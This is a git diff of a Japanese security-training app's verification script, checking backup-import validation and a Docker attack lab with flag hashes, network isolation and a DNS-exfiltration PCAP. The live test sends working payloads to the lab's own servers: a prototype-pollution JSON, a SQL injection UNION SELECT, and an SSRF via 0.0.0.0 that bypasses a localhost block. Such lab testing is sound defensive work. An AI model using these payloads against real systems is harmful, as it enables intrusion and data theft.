@@ -309,6 +309,7 @@ const sample = {
   secverify_events_v1: { badges: { "event-r8": { at: "2026-12-10T00:00:00.000Z", badgeTitle: "テナントの壁を守った設計者", roundLabel: "第8回" } } },
   secverify_incident_progress_v1: { cases: { "case01-ato": { solved: { q3: "c" } } } },
   secverify_recon_v1: { reconMasterUnlocked: true, ctf: { q1: true, q2: false, q3: false } },
+  secverify_real_lab_v1: { solved: { m1: true, m2: false, m3: true, m4: false } },
 };
 for (const [k, v] of Object.entries(sample)) store.set(k, JSON.stringify(v));
 const exp = PB.buildBackup(new Date(2026, 11, 11));
@@ -336,6 +337,9 @@ const rejects = [
   ["JSON ではない", "これは JSON ではありません"],
   ["サイズ超過", "x".repeat(PB.MAX_IMPORT_CHARS + 1)],
   ["空", "   "],
+  ["実機ラボ: 未知のミッション", `{"format":"secverify-backup","version":1,"exportedAt":"2026-12-11T00:00:00.000Z","data":{"secverify_real_lab_v1":{"solved":{"m1":true,"m9":true}}}}`],
+  ["実機ラボ: 型違反", `{"format":"secverify-backup","version":1,"exportedAt":"2026-12-11T00:00:00.000Z","data":{"secverify_real_lab_v1":{"solved":{"m1":"yes","m2":true,"m3":true,"m4":true}}}}`],
+  ["実機ラボ: __proto__ 汚染", `{"format":"secverify-backup","version":1,"exportedAt":"2026-12-11T00:00:00.000Z","data":{"secverify_real_lab_v1":{"solved":{"__proto__":{"m1":true},"m1":true,"m2":true,"m3":true,"m4":true}}}}`],
 ];
 const before = JSON.stringify([...store.entries()]);
 for (const [name, payload] of rejects) {
@@ -345,6 +349,202 @@ for (const [name, payload] of rejects) {
 if (({}).polluted !== undefined || Object.prototype.polluted !== undefined) fail("プロトタイプ汚染が発生しました");
 if (JSON.stringify([...store.entries()]) !== before) fail("拒否したのに、保存データが変化しました");
 console.log("  往復一致・件数プレビュー・不正データ " + rejects.length + " 種の拒否（__proto__ / constructor / prototype を含む）を確認");
+
+// ---- 実機ラボ（labs/docker-range）: 構成・フラグのハッシュ照合・隔離設計・PCAP・実サーバー ----
+console.log("\n実機ラボ（labs/docker-range）:");
+{
+  const { createHash } = await import("node:crypto");
+  const { spawn, spawnSync } = await import("node:child_process");
+  const os = await import("node:os");
+  const sha = (x) => createHash("sha256").update(x).digest("hex");
+  const rd = (p) => fs.readFileSync(path.join(ROOT, p), "utf8");
+  const L = "labs/docker-range/";
+  const required = [
+    "docker-compose.yml",
+    "docker-compose.codespaces.yml",
+    "README.md",
+    "target-web/Dockerfile",
+    "target-web/server.js",
+    "target-internal/Dockerfile",
+    "target-internal/server.js",
+    "attacker/Dockerfile",
+    "attacker/gen_pcap.py",
+    "attacker/MISSIONS.txt",
+  ].map((p) => L + p);
+  required.push(".devcontainer/real-lab/devcontainer.json");
+  const missing = required.filter((p) => !fs.existsSync(path.join(ROOT, p)));
+  if (missing.length) fail("実機ラボのファイルが不足: " + missing.join(", "));
+
+  const { REAL_MISSIONS, CODESPACES_URL, REAL_LAB_REPO } = await import(SRC + "data/realLabData.ts");
+  const PR = await import(SRC + "lib/realLabProgress.ts");
+  if (REAL_MISSIONS.length !== 4 || PR.REAL_LAB_TOTAL !== 4) fail("実機ラボのミッション数が 4 ではありません");
+  for (const m of REAL_MISSIONS) {
+    if (m.hints.length !== 3 || m.hints.some((h) => !h)) fail(m.id + ": 3 段階ヒントが不完全");
+    if (!/^[0-9a-f]{64}$/.test(m.hash)) fail(m.id + ": ハッシュ形式が不正");
+    if (!m.explain.attack || !m.explain.cause || !m.explain.defense) fail(m.id + ": 解説（攻撃・原因・防御）が不足");
+  }
+
+  // 1) 実フラグ（labs 側のソースから抽出）の SHA-256 が、realLabData のハッシュと一致する
+  if (!missing.length) {
+    const grab = (file, re) => (rd(L + file).match(re) || [])[1];
+    const flags = {
+      m1: grab("target-web/server.js", /const FLAG1 = "(FLAG\{[^}]+\})"/),
+      m2: grab("target-web/server.js", /const FLAG2 = "(FLAG\{[^}]+\})"/),
+      m3: grab("target-internal/server.js", /const FLAG3 = "(FLAG\{[^}]+\})"/),
+      m4: grab("attacker/gen_pcap.py", /FLAG4 = "(FLAG\{[^}]+\})"/),
+    };
+    for (const m of REAL_MISSIONS) {
+      if (!flags[m.id]) fail(m.id + ": labs 側のソースから実フラグを取り出せません");
+      else if (sha(flags[m.id]) !== m.hash) fail(m.id + ": 実フラグの SHA-256 が realLabData のハッシュと一致しません");
+    }
+    if (new Set(Object.values(flags)).size !== 4) fail("実フラグが重複しています");
+
+    // 2) src/ 配下に、生フラグ（FLAG{...}）が 1 件もない
+    const walk = (d) => fs.readdirSync(d, { withFileTypes: true }).flatMap((e) => (e.isDirectory() ? walk(path.join(d, e.name)) : [path.join(d, e.name)]));
+    const leaks = walk(path.join(ROOT, "src")).filter((p) => {
+      const t = fs.readFileSync(p, "utf8");
+      return /FLAG\{[A-Za-z0-9_]{6,}\}/.test(t) || Object.values(flags).some((v) => v && t.includes(v));
+    });
+    if (leaks.length) fail("src/ に生フラグが含まれています: " + leaks.map((p) => path.relative(ROOT, p)).join(", "));
+
+    // 3) docker-compose.yml の隔離設計
+    const stripC = (t) => t.split(/\r?\n/).map((l) => l.replace(/\s*#.*$/, "")).join("\n");
+    const yml = stripC(rd(L + "docker-compose.yml"));
+    const lines = yml.split(/\r?\n/);
+    if (/0\.0\.0\.0/.test(yml)) fail("docker-compose.yml に 0.0.0.0 があります");
+    // ホストへ公開する形（"host:container" / "ip:host:container"）は、127.0.0.1 限定でなければ不可
+    for (const l of lines) {
+      if (/^\s*-\s*["']?(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}:)?\d+:\d+/.test(l) && !/^\s*-\s*["']?127\.0\.0\.1:\d+:\d+/.test(l)) fail("ホストへ公開するポートが 127.0.0.1 限定ではありません: " + l.trim());
+    }
+    const netBlock = yml.slice(yml.indexOf("\nnetworks:\n"));
+    for (const n of ["dmz", "backend"]) {
+      if (!new RegExp(n + ":\\s*\\n\\s+internal:\\s*true").test(netBlock)) fail("ネットワーク " + n + " が internal: true ではありません");
+    }
+    const svc = (name) => {
+      const a = yml.indexOf("\n  " + name + ":\n");
+      const rest = yml.slice(a + 1);
+      const m = rest.slice(1).search(/\n  [a-z-]+:\n|\nnetworks:\n/);
+      return m < 0 ? rest : rest.slice(0, m + 1);
+    };
+    if (!/networks:\s*\[backend\]/.test(svc("target-internal"))) fail("target-internal が backend のみではありません");
+    if (/\bports:/.test(svc("target-internal"))) fail("target-internal がホストへポートを公開しています");
+    if (/backend/.test(svc("attacker"))) fail("attacker が backend に接続しています（SSRF を経由しないと内部へ届かない設計が崩れます）");
+    if (/\bports:/.test(yml)) fail("ホストへ公開するポート（ports:）があります。このレンジは、公開ポートなしの設計です");
+    const cs = stripC(rd(L + "docker-compose.codespaces.yml"));
+    if (/target-(web|internal)/.test(cs) || /\bports:/.test(cs)) fail("codespaces 用の上書きが、攻撃対象や公開ポートを変更しています");
+
+    // 4) devcontainer
+    const dc = JSON.parse(rd(".devcontainer/real-lab/devcontainer.json"));
+    if (dc.service !== "attacker") fail("devcontainer の service が attacker ではありません");
+    for (const c of dc.dockerComposeFile) if (!fs.existsSync(path.resolve(ROOT, ".devcontainer/real-lab", c))) fail("devcontainer が参照する compose がありません: " + c);
+
+    // 5) Codespaces URL と git remote の整合
+    const gr = spawnSync("git", ["remote", "get-url", "origin"], { cwd: ROOT, encoding: "utf8" });
+    if (gr.status === 0) {
+      const mm = gr.stdout.trim().match(/github\.com[:/]([^/]+\/[^/.]+?)(?:\.git)?$/);
+      if (mm && mm[1] !== REAL_LAB_REPO) fail(`Codespaces のリポジトリ(${REAL_LAB_REPO}) が git remote(${mm[1]}) と異なります`);
+    }
+    if (!CODESPACES_URL.startsWith("https://codespaces.new/" + REAL_LAB_REPO)) fail("Codespaces URL の形式が不正");
+
+    // 6) docker compose config（Docker があるときだけ）
+    const dk = spawnSync("docker", ["compose", "-f", path.join(ROOT, L, "docker-compose.yml"), "config", "-q"], { encoding: "utf8" });
+    const dockerNote = dk.error ? "Docker 未導入のため compose config はスキップ" : dk.status === 0 ? "docker compose config OK" : (fail("docker compose config が失敗: " + dk.stderr), "docker compose config 失敗");
+
+    // 7) PCAP 生成（python があるときだけ）→ 有効な libpcap か・DNS 持ち出しを復元して旗に一致
+    let pcapNote = "python 未導入のため PCAP 生成はスキップ";
+    const tmpPcap = path.join(os.tmpdir(), "secverify_exfil_check.pcap");
+    for (const py of ["python3", "python"]) {
+      const r = spawnSync(py, ["-I", path.join(ROOT, L, "attacker/gen_pcap.py"), tmpPcap], { encoding: "utf8" });
+      if (r.status !== 0) continue;
+      const buf = fs.readFileSync(tmpPcap);
+      if (buf.readUInt32LE(0) !== 0xa1b2c3d4) fail("PCAP のマジックナンバーが 0xa1b2c3d4 ではありません");
+      if (buf.readUInt32LE(20) !== 1) fail("PCAP のリンクタイプが Ethernet ではありません");
+      let off = 24;
+      const names = [];
+      let packets = 0;
+      while (off + 16 <= buf.length) {
+        const caplen = buf.readUInt32LE(off + 8);
+        const pkt = buf.subarray(off + 16, off + 16 + caplen);
+        off += 16 + caplen;
+        packets++;
+        if (pkt.readUInt16BE(12) !== 0x0800 || pkt[23] !== 17 || pkt.readUInt16BE(36) !== 53) continue; // IPv4 / UDP / dport 53
+        let p = 14 + 20 + 8 + 12;
+        const labels = [];
+        while (pkt[p]) {
+          labels.push(pkt.subarray(p + 1, p + 1 + pkt[p]).toString("ascii"));
+          p += pkt[p] + 1;
+        }
+        names.push(labels.join("."));
+      }
+      if (off !== buf.length) fail("PCAP のレコード境界が不正です");
+      const parts = names.map((n) => n.match(/^(\d\d)\.([A-Za-z0-9_-]+)\.sync\.corp-update\.test$/)).filter(Boolean).sort((a, b) => a[1] - b[1]);
+      const joined = parts.map((x) => x[2]).join("");
+      const decoded = Buffer.from(joined.replace(/-/g, "+").replace(/_/g, "/"), "base64").toString("utf8");
+      if (decoded !== flags.m4) fail("PCAP の DNS 持ち出しデータから、Mission 4 の旗を復元できません");
+      if (buf.includes(Buffer.from(flags.m4))) fail("PCAP に旗が平文で入っています（strings だけで読めてしまう）");
+      pcapNote = `PCAP 生成 OK（${packets} パケット・マジック 0xa1b2c3d4・DNS 持ち出しから旗を復元）`;
+      fs.rmSync(tmpPcap, { force: true });
+      break;
+    }
+
+    // 8) 実サーバーを起動して、ミッション 1〜3 が成立することを確認（node:sqlite があるときだけ）
+    let liveNote = "node:sqlite 未対応のためサーバー起動テストはスキップ";
+    let hasSqlite = true;
+    try {
+      await import("node:sqlite");
+    } catch {
+      hasSqlite = false;
+    }
+    if (hasSqlite) {
+      const portA = 19300 + Math.floor(Math.random() * 300);
+      const portB = portA + 400;
+      const dbp = path.join(os.tmpdir(), `secverify_range_${process.pid}.db`);
+      const a = spawn(process.execPath, [path.join(ROOT, L, "target-internal/server.js")], { env: { ...process.env, PORT: String(portA) }, stdio: "ignore" });
+      const b = spawn(process.execPath, ["--disable-warning=ExperimentalWarning", path.join(ROOT, L, "target-web/server.js")], { env: { ...process.env, PORT: String(portB), DB_PATH: dbp }, stdio: "ignore" });
+      try {
+        const base = `http://127.0.0.1:${portB}`;
+        for (let i = 0; i < 40; i++) {
+          try {
+            await fetch(base + "/robots.txt");
+            break;
+          } catch {
+            await new Promise((r) => setTimeout(r, 150));
+          }
+        }
+        const t1 = await (await fetch(base + "/robots.txt")).text();
+        const st = await (await fetch(base + "/internal-status")).json();
+        const bak = await (await fetch(base + st.backups[0])).text();
+        if (!t1.includes("/internal-status") || !bak.includes(flags.m1)) fail("Mission 1: robots.txt → /internal-status → バックアップ の経路で旗が得られません");
+        const q = "zzz' UNION SELECT id,label,flag FROM secret_flags--";
+        const sqli = await (await fetch(base + "/api/products?q=" + encodeURIComponent(q))).text();
+        if (!sqli.includes(flags.m2)) fail("Mission 2: UNION SELECT で旗が得られません");
+        const safe = await (await fetch(base + "/api/products?q=key")).text();
+        if (safe.includes("FLAG{")) fail("Mission 2: 通常の検索に旗が漏れています");
+        const ssrf = await fetch(base + "/api/fetch-preview", { method: "POST", body: JSON.stringify({ url: `http://0.0.0.0:${portA}/metadata/token` }) });
+        if (!(await ssrf.text()).includes(flags.m3)) fail("Mission 3: SSRF で内部メタデータの旗が得られません");
+        const blocked = await fetch(base + "/api/fetch-preview", { method: "POST", body: JSON.stringify({ url: `http://127.0.0.1:${portA}/metadata/token` }) });
+        if (blocked.status !== 403) fail("Mission 3: localhost/127.0.0.1 の形だけの遮断が働いていません");
+        liveNote = "実サーバー起動テスト OK（Mission 1〜3 が成立）";
+      } catch (e) {
+        fail("実サーバーの起動テストが失敗: " + e);
+      } finally {
+        a.kill();
+        b.kill();
+        await new Promise((r) => setTimeout(r, 300));
+        try {
+          fs.rmSync(dbp, { force: true });
+        } catch {
+          /* 一時ファイル。消せなくても検証結果には影響しない */
+        }
+      }
+    }
+    console.log(`  構成ファイル ${required.length} 件・実フラグ 4 件の SHA-256 が realLabData と一致・src/ に生フラグ 0 件`);
+    console.log("  compose: 公開ポートなし・全ネットワーク internal・target-internal は backend のみ（attacker から直接不可）");
+    console.log("  " + dockerNote);
+    console.log("  " + pcapNote);
+    console.log("  " + liveNote);
+  }
+}
 
 console.log(failures ? `\nFAILED (${failures})` : "\nALL OK");
 process.exit(failures ? 1 : 0);
